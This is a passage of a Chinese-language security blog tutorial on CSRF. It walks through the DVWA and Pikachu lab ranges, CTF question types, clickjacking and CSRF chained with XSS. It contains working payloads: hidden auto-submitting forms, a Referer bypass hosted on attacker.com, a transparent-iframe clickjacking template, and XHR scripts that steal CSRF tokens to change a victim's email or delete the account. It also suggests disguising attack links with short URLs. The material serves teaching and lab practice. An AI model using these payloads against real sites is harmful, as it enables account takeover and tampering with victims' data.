+<pre><code>http://target.com/DVWA/vulnerabilities/csrf/?password_new=123&amp;password_conf=123&amp;Change=Change
+</code></pre>
+<pre><code class="language-html">&lt;!-- 自动触发 --&gt;
+&lt;img src=&quot;http://target.com/DVWA/vulnerabilities/csrf/?password_new=hacked&amp;password_conf=hacked&amp;Change=Change&quot; style=&quot;display:none&quot;&gt;
+</code></pre>
+<p>由于 URL 过于明显，实战中建议用<strong>短链接</strong>伪装。</p>
+<h4>Medium — Referer 校验</h4>
+<pre><code class="language-php">if( stripos( $_SERVER[ 'HTTP_REFERER' ] ,$_SERVER[ 'SERVER_NAME' ]) !== false )
+</code></pre>
+<p>代码要求 Referer 头必须包含服务器 Host。利用<strong>文件名绕过</strong>：</p>
+<pre><code>攻击者页面路径: http://attacker.com/target-server-ip.html
+                                ↑ 文件名包含目标 Host → Referer 包含目标 IP → 通过校验
+</code></pre>
+<pre><code class="language-html">&lt;!-- 保存为包含目标Host的文件名, 如 192.168.1.1.html --&gt;
+&lt;html&gt;
+&lt;body&gt;
+&lt;script&gt;history.pushState('', '', '/')&lt;/script&gt;
+&lt;form action=&quot;http://192.168.1.1/DVWA/vulnerabilities/csrf/&quot; method=&quot;GET&quot;&gt;
+  &lt;input type=&quot;hidden&quot; name=&quot;password_new&quot; value=&quot;hacked&quot; /&gt;
+  &lt;input type=&quot;hidden&quot; name=&quot;password_conf&quot; value=&quot;hacked&quot; /&gt;
+  &lt;input type=&quot;hidden&quot; name=&quot;Change&quot; value=&quot;Change&quot; /&gt;
+&lt;/form&gt;
+&lt;script&gt;document.forms[0].submit();&lt;/script&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<h4>High — Anti-CSRF Token</h4>
+<p>增加了 <code>generateSessionToken()</code> + <code>checkToken()</code> 机制。</p>
+<p><strong>方法一：XSS 获取 Token</strong></p>
+<p>利用同站的 XSS 漏洞跨页面读取 Token：</p>
+<pre><code class="language-html">&lt;iframe src=&quot;../csrf/&quot; onload=alert(frames[0].document.getElementsByName('user_token')[0].value)&gt;
+</code></pre>
+<p>将获取的 Token 拼接到 CSRF 请求中即可完成攻击。</p>
+<p><strong>方法二：Burp CSRF Token Tracker 插件</strong></p>
+<p>安装插件 → 添加 Host 和 Token 参数名 → 插件自动同步最新 Token，在 Repeater 中可直接重放攻击。</p>
+<h3>7.5 Pikachu 靶场</h3>
+<h4>CSRF GET</h4>
+<p>个人信息修改通过 GET 参数传递：</p>
+<pre><code>http://target.com/pikachu/vul/csrf/csrfget/csrf_get_edit.php?sex=男&amp;phonenum=13800138000&amp;add=beijing&amp;email=test@qq.com&amp;submit=submit
+</code></pre>
+<pre><code class="language-html">&lt;a href=&quot;http://target.com/pikachu/vul/csrf/csrfget/csrf_get_edit.php?sex=女&amp;phonenum=123456&amp;add=hacked&amp;email=hack@evil.com&amp;submit=submit&quot;&gt;点击查看详情&lt;/a&gt;
+</code></pre>
+<p>受害者点击 → 个人信息被篡改。</p>
+<h4>CSRF POST</h4>
+<p>用 Burp Suite 抓取修改信息的 POST 请求 → 右键 Engagement tools → Generate CSRF PoC → 生成完整 HTML 表单。</p>
+<h4>CSRF Token</h4>
+<p>同样使用 Burp CSRF Token Tracker 插件自动追踪并更新 Token 值，完成攻击。</p>
+<hr />
+<h2>八、CTF 比赛中的 CSRF 考点</h2>
+<h3>8.1 常见题型</h3>
+<ol>
+<li>
+<p><strong>基础 CSRF 利用</strong>
+   - 无 Token 保护的表单 POST
+   - 修改邮箱/密码/权限等敏感操作
+   - 通常需要结合 XSS 或钓鱼链接</p>
+</li>
+<li>
+<p><strong>Token 绕过</strong>
+   - Token 可预测（时间戳、Base64 编码）
+   - Token 不验证/弱验证
+   - Cookie 双重提交绕过（子域名 Cookie 注入）</p>
+</li>
+<li>
+<p><strong>SameSite 绕过</strong>
+   - 利用 GET 请求绕过 Lax
+   - 方法重写（<code>_method=DELETE</code>）
+   - 子域名 XSS 链</p>
+</li>
+<li>
+<p><strong>JSON/Multipart CSRF</strong>
+   - Content-Type 降级攻击
+   - text/plain 伪装 JSON
+   - CORS 配置错误链</p>
+</li>
+<li>
+<p><strong>OAuth/SSO CSRF</strong>
+   - State 参数缺失
+   - 回调 URL 未验证
+   - Account Takeover via OAuth CSRF</p>
+</li>
+<li>
+<p><strong>链式攻击</strong>
+   - XSS → 读取 CSRF Token → CSRF
+   - ClickJacking → 绕过 CSRF Token → 敏感操作
+   - CSPT (Client-Side Path Traversal) → CSRF</p>
+</li>
+</ol>
+<h3>8.2 CTF 解题策略</h3>
+<pre><code>1. 识别所有状态变更端点（修改资料、转账、管理员操作等）
+2. 检查是否有 CSRF Token 及其实现质量
+3. 检查 SameSite 属性
+4. 查看 CORS 配置
+5. 尝试 Content-Type 变更
+6. 检查是否有 GET 版本的 POST 端点
+7. 检查 OAuth 流程
+8. 利用已有 XSS 绕过 CSRF 防御
+</code></pre>
+<h3>8.3 CSRF 在 CTF 中的定位</h3>
+<table>
+<thead>
+<tr>
+<th>场景</th>
+<th>CSRF 角色</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>独立 Web 题</td>
+<td>作为核心漏洞考察</td>
+</tr>
+<tr>
+<td>综合渗透题</td>
+<td>作为链式攻击的一环</td>
+</tr>
+<tr>
+<td>Crypto + Web</td>
+<td>与 Token 预测结合</td>
+</tr>
+<tr>
+<td>区块链/DeFi</td>
+<td>与智能合约交互结合</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2>九、CSRF 与 ClickJacking（点击劫持）</h2>
+<p>当 CSRF 防御完善但缺少 <code>X-Frame-Options</code> 或 CSP <code>frame-ancestors</code> 时：</p>
+<h3>攻击原理</h3>
+<pre><code>1. 目标页面可被嵌入 iframe（无 X-Frame-Options）
+2. 攻击者创建透明的 iframe 叠加层
+3. 受害者看到的是攻击者页面，但点击操作落在隐藏的 iframe 中的目标按钮上
+4. 点击来自同源（iframe 内部）→ 绕过 CSRF Token 验证
+</code></pre>
+<h3>PoC 模板</h3>
+<pre><code class="language-html">&lt;html&gt;
+&lt;body&gt;
+&lt;div style=&quot;position:relative&quot;&gt;
+  &lt;iframe src=&quot;https://target.com/account/settings&quot;
+    style=&quot;opacity:0.0001; position:absolute; top:0; left:0;
+           width:500px; height:500px; z-index:2;&quot;&gt;
+  &lt;/iframe&gt;
+  &lt;button style=&quot;position:absolute; top:250px; left:200px; z-index:1;
+                 padding:20px; font-size:24px;&quot;&gt;
+    点击领取奖品！
+  &lt;/button&gt;
+&lt;/div&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<hr />
+<h2>十、CSRF + XSS 组合攻击</h2>
+<p>当 CSRF Token 保护完善但存在 XSS 时，XSS 可以完全绕过 CSRF 防御：</p>
+<pre><code class="language-javascript">// Step 1: XSS 从 DOM 读取 CSRF Token
+var token = document.querySelector('input[name=&quot;csrf_token&quot;]').value;
+
+// Step 2: 携带真实 Token 提交 CSRF 请求
+var xhr = new XMLHttpRequest();
+xhr.open('POST', '/account/delete', true);
+xhr.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');
+xhr.send('confirm=yes&amp;csrf_token=' + token);
+</code></pre>
+<h3>XSS → CSRF 高级利用（先请求页面再提取Token）</h3>
+<pre><code class="language-javascript">// 先请求设置页面，从响应中提取 CSRF Token
+var r = new XMLHttpRequest();
+r.open('GET', '/account/settings', false);
+r.send();
+var token = /csrf_token['&quot;:\s]+([^'&quot;&lt;\s]+)/.exec(r.responseText)[1];
+
+// 再发起真正的 CSRF 攻击
+var f = new XMLHttpRequest();
+f.open('POST', '/account/email/change', true);
+f.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');
+f.send('email=attacker@evil.com&amp;csrf=' + token);
+</code></pre>
+            </div>
+        </section>
+    </div>
+    <div class="board-back"><a href="/notes/">← 板块总览</a><a href="/">返回主页</a></div>
+</div>
+</div>
+            <footer id="footer">
+    <div id="footer-wrap">
+        <div>
+            &copy;
+            2025 - 2026 lgb的小站
+            <span id="footer-icon">
+                <i class="fa-solid fa-font-awesome fa-fw"></i>
+            </span>
+            &commat;lgb
+        </div>
+        <div>
+            Based on the <a target="_blank" rel="noopener" href="https://hexo.io">Hexo Engine</a> &amp;
+            <a target="_blank" rel="noopener" href="https://github.com/theme-particlex/hexo-theme-particlex">ParticleX Theme</a>
+        </div>
+        
+    </div>
+</footer>
+
+        </div>
+        
+        <transition name="fade">
+            <div id="preview" ref="preview" v-show="previewShow">
+                <img id="preview-content" ref="previewContent" />
+            </div>
+        </transition>
+        
+    </div>
+    <div id="tab-title-config"
+        data-enable="1"
+        data-active-title="lgb的小站"
+        data-active-delay="2600"
+        data-default-title="lgb的小站"
+        data-inactive-title="∑(っ°Д°;)っ诶，不见了"
+        data-inactive-scroll-speed="180" hidden></div>
+    <script>
+        (() => {
+            const cfg = document.getElementById("tab-title-config");
+            if (!cfg || cfg.dataset.enable !== "1") return;
+            const dft = cfg.dataset.defaultTitle || document.title;
+            const act = cfg.dataset.activeTitle || dft;
+            const inact = cfg.dataset.inactiveTitle || dft;
+            const delay = Number(cfg.dataset.activeDelay) || 2600;
+            const speed = Number(cfg.dataset.inactiveScrollSpeed) || 180;
+            let timer = null, idx = 0;
+            function scrollTitle(text) {
+                idx = (idx + 1) % (text.length + 1);
+                document.title = text.substring(idx) + text.substring(0, idx);
+                timer = setTimeout(() => scrollTitle(text), speed);
+            }
+            function stopScroll() { clearTimeout(timer); timer = null; }
+            function onVis() {
+                if (document.hidden) { stopScroll(); scrollTitle(inact); }
+                else { stopScroll(); document.title = act; setTimeout(() => { document.title = dft; }, delay); }
+            }
+            document.addEventListener("visibilitychange", onVis);
+            document.title = dft;
+        })();
+    </script>
+    <script src="/js/main.js"></script>
+    
+    
+
+
+
+
+    
+</body>
+</html>
